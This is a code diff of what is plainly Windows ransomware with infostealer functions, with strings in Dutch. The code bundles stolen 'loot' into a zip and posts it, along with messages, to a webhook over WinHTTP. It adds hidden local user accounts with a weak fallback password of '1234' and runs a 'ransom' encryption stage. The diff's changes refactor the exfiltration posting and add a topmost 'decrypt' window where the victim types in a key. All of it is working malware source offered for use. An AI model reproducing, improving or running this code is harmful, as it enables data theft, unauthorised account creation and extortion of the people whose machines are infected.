@@ -186,7 +186,7 @@ static string JStr(const string& s){
     return o+"\"";
 }
 
-static DWORD PostRaw(const string& body,const wstring& ctype){
+static DWORD PostRaw(const BYTE* data,DWORD len,const wstring& ctype){
     wstring u(WEBHOOK);
     size_t s=u.find(L"://"); if(s==wstring::npos) return 0;
     size_t sl=u.find(L'/',s+3); if(sl==wstring::npos) return 0;
@@ -197,7 +197,7 @@ static DWORD PostRaw(const string& body,const wstring& ctype){
     HINTERNET hc=WinHttpConnect(hs,host.c_str(),INTERNET_DEFAULT_HTTPS_PORT,0);
     HINTERNET hr=WinHttpOpenRequest(hc,L"POST",path.c_str(),NULL,NULL,NULL,WINHTTP_FLAG_SECURE);
     wstring hdr=L"Content-Type: "+ctype+L"\r\n";
-    WinHttpSendRequest(hr,hdr.c_str(),-1,(LPVOID)body.data(),(DWORD)body.size(),(DWORD)body.size(),0);
+    WinHttpSendRequest(hr,hdr.c_str(),-1,(LPVOID)data,len,len,0);
     DWORD code=0,cl=sizeof(code);
     WinHttpReceiveResponse(hr,NULL);
     WinHttpQueryHeaders(hr,WINHTTP_QUERY_STATUS_CODE|WINHTTP_QUERY_FLAG_NUMBER,
@@ -208,7 +208,7 @@ static DWORD PostRaw(const string& body,const wstring& ctype){
 
 static void Post(const string& msg){
     string body="{\"content\":"+JStr(msg)+"}";
-    DWORD c=PostRaw(body,L"application/json");
+    DWORD c=PostRaw((const BYTE*)body.data(),(DWORD)body.size(),L"application/json");
     if(c!=200&&c!=204) Log("POST status %lu",(unsigned long)c);
 }
 
@@ -227,7 +227,8 @@ static bool PostFile(const string& content,const wstring& file,const string& fna
     full.insert(full.end(),head.begin(),head.end());
     full.insert(full.end(),data.begin(),data.end());
     full.insert(full.end(),tail.begin(),tail.end());
-    DWORD c=PostRaw(full,L"multipart/form-data; boundary="+wstring(b.begin(),b.end()));
+    DWORD c=PostRaw(full.data(),(DWORD)full.size(),
+        L"multipart/form-data; boundary="+wstring(b.begin(),b.end()));
     Log("POST zip status %lu size %lu",(unsigned long)c,(unsigned long)full.size());
     return c==200||c==204;
 }
@@ -1062,7 +1063,7 @@ static NET_API_STATUS AddOne(const wstring& u){
     ui.usri3_flags=UF_SCRIPT|UF_DONT_EXPIRE_PASSWD;
     DWORD p=0;
     NET_API_STATUS r=NetUserAdd(NULL,3,(LPBYTE)&ui,&p);
-    if(r==NERR_PasswordTooShort||r==NERR_PasswordRestriction){
+    if(r==2245||r==2247){
         ui.usri3_password=L"1234";
         p=0;
         r=NetUserAdd(NULL,3,(LPBYTE)&ui,&p);
@@ -1165,6 +1166,59 @@ static bool LoadState(){
     memcpy(g_key,hh,32);
     Log("state geladen, key=%s users=%d",g_keyHex.c_str(),(int)g_made.size());
     return true;
+}
+
+// ---------- key invoer ----------
+static HWND g_akeyEdit=NULL;
+static bool g_akeyDone=false;
+
+static LRESULT CALLBACK AKeyEditProc(HWND h,UINT m,WPARAM w,LPARAM l){
+    if(m==WM_CHAR&&w==VK_RETURN){ g_akeyDone=true; return 0; }
+    return CallWindowProcW((WNDPROC)GetWindowLongPtrW(h,GWLP_USERDATA),h,m,w,l);
+}
+
+static LRESULT CALLBACK AKeyProc(HWND h,UINT m,WPARAM w,LPARAM l){
+    switch(m){
+    case WM_CREATE:{
+        CreateWindowW(L"STATIC",L"Voer de key in:",WS_CHILD|WS_VISIBLE,20,20,360,24,h,NULL,NULL,NULL);
+        g_akeyEdit=CreateWindowW(L"EDIT",L"",WS_CHILD|WS_VISIBLE|WS_BORDER|ES_CENTER,
+            20,52,360,30,h,NULL,NULL,NULL);
+        SetWindowLongPtrW(g_akeyEdit,GWLP_USERDATA,
+            (LONG_PTR)SetWindowLongPtrW(g_akeyEdit,GWLP_WNDPROC,(LONG_PTR)AKeyEditProc));
+        CreateWindowW(L"BUTTON",L"OK",WS_CHILD|WS_VISIBLE|BS_PUSHBUTTON,
+            160,98,80,30,h,(HMENU)2,NULL,NULL);
+        SetFocus(g_akeyEdit);
+        return 0;
+    }
+    case WM_COMMAND:
+        if(LOWORD(w)==2){ g_akeyDone=true; return 0; }
+        return 0;
+    case WM_CLOSE: g_akeyDone=true; return 0;
+    }
+    return DefWindowProcW(h,m,w,l);
+}
+
+static bool AskKey(wstring& out){
+    WNDCLASSEXW wc{sizeof(wc)};
+    wc.lpfnWndProc=AKeyProc;
+    wc.hInstance=GetModuleHandleW(NULL);
+    wc.hCursor=LoadCursor(NULL,IDC_ARROW);
+    wc.hbrBackground=(HBRUSH)(COLOR_BTNFACE+1);
+    wc.lpszClassName=L"NoEscAsk";
+    RegisterClassExW(&wc);
+    HWND h=CreateWindowExW(WS_EX_TOPMOST,wc.lpszClassName,L"decrypt",
+        WS_OVERLAPPED|WS_CAPTION|WS_SYSMENU|WS_VISIBLE,420,320,410,175,
+        NULL,NULL,wc.hInstance,NULL);
+    ShowWindow(h,SW_SHOW);
+    MSG msg;
+    while(!g_akeyDone&&GetMessageW(&msg,NULL,0,0)){
+        TranslateMessage(&msg); DispatchMessageW(&msg);
+    }
+    wchar_t b[128]={0};
+    GetWindowTextW(g_akeyEdit,b,127);
+    out=b;
+    DestroyWindow(h);
+    return !out.empty();
 }
 
 // ---------- ransom ----------
@@ -1431,9 +1485,8 @@ static void StageOne(){
     if(MakeZip(loot,zip)) PostFile(content,zip,"troll_"+g_pc+".zip");
     else Post(content+"\n\nzip FAIL:\n```\n"+g_log.substr(0,1400)+"\n```");
 
-    ULONGLONG t0=GetTickCount64();
     while(GetTickCount64()-g_meltStart<MIN_MELT) Sleep(150);
-    t0=GetTickCount64();
+    ULONGLONG t0=GetTickCount64();
     while(!g_encDone&&GetTickCount64()-t0<ENC_WAIT) Sleep(200);
     if(!g_encDone) Log("enc timeout");
     g_meltStop=true;
@@ -1497,9 +1550,22 @@ int WINAPI wWinMain(HINSTANCE hi,HINSTANCE,LPWSTR,int){
     if(dec){
         Log("decrypt.exe modus");
         if(!LoadState()){
-            MessageBoxW(NULL,L"geen state gevonden in %LOCALAPPDATA%\\NoEsc",
-                L"decrypt",MB_ICONERROR);
-            return 0;
+            wstring typed;
+            if(!AskKey(typed)){
+                MessageBoxW(NULL,L"geen key ingevoerd",L"decrypt",MB_ICONERROR);
+                return 0;
+            }
+            string t=Narrow(typed);
+            for(char& c: t) c=(char)tolower((unsigned char)c);
+            while(!t.empty()&&(t.back()==' '||t.back()=='\r'||t.back()=='\n')) t.pop_back();
+            g_keyHex=t;
+            BYTE hh[32];
+            if(!Sha256((BYTE*)g_keyHex.data(),(DWORD)g_keyHex.size(),hh)){
+                MessageBoxW(NULL,L"key ongeldig",L"decrypt",MB_ICONERROR);
+                return 0;
+            }
+            memcpy(g_key,hh,32);
+            Log("handmatige key %s",g_keyHex.c_str());
         }
         Finish();
         return 0;
